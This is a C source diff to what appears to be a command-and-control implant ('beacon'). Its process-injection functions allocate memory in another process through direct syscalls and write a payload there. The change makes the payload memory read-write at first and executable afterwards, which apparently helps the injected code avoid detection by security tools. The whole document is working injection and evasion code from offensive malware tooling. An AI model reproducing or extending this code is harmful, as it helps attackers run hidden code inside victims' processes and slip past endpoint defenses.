@@ -490,6 +490,7 @@ VOID BeaconInjectProcess( HANDLE hProc, int pid, char* payload, int p_len, int p
     PVOID             p_RemoteBuf      = NULL;
     SIZE_T            Size             = 0;
     NTSTATUS          Status           = STATUS_SUCCESS;
+    ULONG             OldProtection    = 0;
     CLIENT_ID         ClientID         = { 0 } ;
     OBJECT_ATTRIBUTES ObjectAttributes = { 0 };
 
@@ -504,7 +505,7 @@ VOID BeaconInjectProcess( HANDLE hProc, int pid, char* payload, int p_len, int p
 
     // allocate memory space for payload
     Size = p_len * sizeof( CHAR );
-    Status = SysNtAllocateVirtualMemory(hProc, &p_RemoteBuf, 0, &Size, (MEM_RESERVE | MEM_COMMIT), PAGE_EXECUTE_READWRITE);
+    Status = SysNtAllocateVirtualMemory(hProc, &p_RemoteBuf, 0, &Size, (MEM_RESERVE | MEM_COMMIT), PAGE_READWRITE);
     if ( ! NT_SUCCESS( Status ) )
         return;
 
@@ -512,9 +513,14 @@ VOID BeaconInjectProcess( HANDLE hProc, int pid, char* payload, int p_len, int p
     if ( ! NT_SUCCESS( Status ) )
         return;
 
+    // the payload only needs to be executable once it got written over
+    Status = SysNtProtectVirtualMemory(hProc, &p_RemoteBuf, &Size, PAGE_EXECUTE_READ, &OldProtection);
+    if ( ! NT_SUCCESS( Status ) )
+        return;
+
     // allocate memory space for argument
     Size = a_len * sizeof( CHAR );
-    Status = SysNtAllocateVirtualMemory(hProc, &a_RemoteBuf, 0, &Size, (MEM_RESERVE | MEM_COMMIT), PAGE_EXECUTE_READWRITE);
+    Status = SysNtAllocateVirtualMemory(hProc, &a_RemoteBuf, 0, &Size, (MEM_RESERVE | MEM_COMMIT), PAGE_READWRITE);
     if ( ! NT_SUCCESS( Status ) )
         return;
 
@@ -533,10 +539,11 @@ VOID BeaconInjectTemporaryProcess( PROCESS_INFORMATION* pInfo, char* payload, in
     PVOID a_RemoteBuf;
     SIZE_T Size;
     NTSTATUS Status;
+    ULONG  OldProtection;
 
     // allocate memory space for payload
     Size = p_len * sizeof(char);
-    Status = SysNtAllocateVirtualMemory(pInfo->hProcess, &p_RemoteBuf, 0, &Size, (MEM_RESERVE | MEM_COMMIT), PAGE_EXECUTE_READWRITE);
+    Status = SysNtAllocateVirtualMemory(pInfo->hProcess, &p_RemoteBuf, 0, &Size, (MEM_RESERVE | MEM_COMMIT), PAGE_READWRITE);
     if (Status != STATUS_SUCCESS) {
         return;
     }
@@ -546,9 +553,15 @@ VOID BeaconInjectTemporaryProcess( PROCESS_INFORMATION* pInfo, char* payload, in
         return;
     }
 
+    // the payload only needs to be executable once it got written over
+    Status = SysNtProtectVirtualMemory(pInfo->hProcess, &p_RemoteBuf, &Size, PAGE_EXECUTE_READ, &OldProtection);
+    if (Status != STATUS_SUCCESS) {
+        return;
+    }
+
     // allocate memory space for argument
     Size = a_len * sizeof(char);
-    Status = SysNtAllocateVirtualMemory(pInfo->hProcess, &a_RemoteBuf, 0, &Size, (MEM_RESERVE | MEM_COMMIT), PAGE_EXECUTE_READWRITE);
+    Status = SysNtAllocateVirtualMemory(pInfo->hProcess, &a_RemoteBuf, 0, &Size, (MEM_RESERVE | MEM_COMMIT), PAGE_READWRITE);
     if (Status != STATUS_SUCCESS) {
         return;
     }
